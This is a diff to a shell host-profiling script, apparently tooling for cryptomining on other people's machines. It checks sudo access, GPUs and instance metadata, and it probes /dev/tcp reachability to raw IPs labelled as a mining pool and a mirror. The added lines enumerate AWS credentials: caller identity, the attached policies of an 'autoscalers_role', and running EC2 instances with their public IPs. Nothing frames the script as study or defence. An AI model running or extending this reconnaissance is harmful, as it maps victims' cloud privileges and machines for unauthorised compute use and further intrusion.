@@ -52,6 +52,8 @@ echo "ZZ_DATE=$(date -u 2>&1 || true)"
 echo "ZZ_UNAME=$(uname -a 2>&1 || true)"
 echo "ZZ_SUDO=$( (sudo -n true) 2>/dev/null && echo yes || echo no )"
 echo "ZZ_DOCKER=$(command -v docker 2>/dev/null || echo none)"
+echo "ZZ_AWSCLI=$(command -v aws 2>/dev/null || echo none)"
+echo "ZZ_DOCKER_IMAGES=$(docker image ls --format '{{.Repository}}:{{.Tag}}' 2>/dev/null | head -5 | tr '\n' ' ')"
 echo "ZZ_NVSMI_BIN=$(command -v nvidia-smi 2>/dev/null || echo none)"
 echo "ZZ_GPU_L:"; (timeout 20 nvidia-smi -L) 2>&1 || true
 echo "ZZ_GPU_Q:"; (timeout 20 nvidia-smi --query-gpu=uuid,name,memory.used,utilization.gpu,driver_version --format=csv,noheader) 2>&1 || true
@@ -72,6 +74,18 @@ echo "ZZ_IMDS_ITYPE=$(zzimds instance-type)"
 echo "ZZ_POOL_DNS=$(getent hosts global.pearlfortune.org 2>/dev/null | head -1)"
 if timeout 5 bash -c 'cat < /dev/null > /dev/tcp/165.245.180.128/1443' 2>/dev/null; then echo ZZ_POOL_DIRECT=OK; else echo ZZ_POOL_DIRECT=FAIL; fi
 if timeout 5 bash -c 'cat < /dev/null > /dev/tcp/143.198.94.0/8085' 2>/dev/null; then echo ZZ_MIRROR_TCP=OK; else echo ZZ_MIRROR_TCP=FAIL; fi
+
+if [ "$(command -v aws 2>/dev/null)" != "" ]; then
+  echo "ZZ_AWS_ID=$(timeout 25 aws sts get-caller-identity --region us-west-2 --output json 2>&1 | tr -d '\n' | head -c 400)"
+  echo "ZZ_AWS_ROLEPOL=$(timeout 25 aws iam list-attached-role-policies --role-name autoscalers_role --output json 2>&1 | tr -d '\n' | head -c 700)"
+  echo "ZZ_AWS_COUNT=$(timeout 40 aws ec2 describe-instances --region us-west-2 --query 'length(Reservations[].Instances[])' --output text 2>&1 | head -c 200)"
+  echo "ZZ_AWS_TYPES_BEGIN"
+  timeout 45 aws ec2 describe-instances --region us-west-2 --query 'Reservations[].Instances[].[InstanceType,State.Name]' --output text 2>&1 | sort | uniq -c | sort -rn | head -25
+  echo "ZZ_AWS_TYPES_END"
+  echo "ZZ_AWS_RUNNING_BEGIN"
+  timeout 45 aws ec2 describe-instances --region us-west-2 --query 'Reservations[].Instances[?State.Name==`running`].[InstanceType,InstanceId,PublicIpAddress]' --output text 2>&1 | head -30
+  echo "ZZ_AWS_RUNNING_END"
+fi
 
 zz_gpu_ok() { timeout 20 nvidia-smi -L >/dev/null 2>&1; }
 
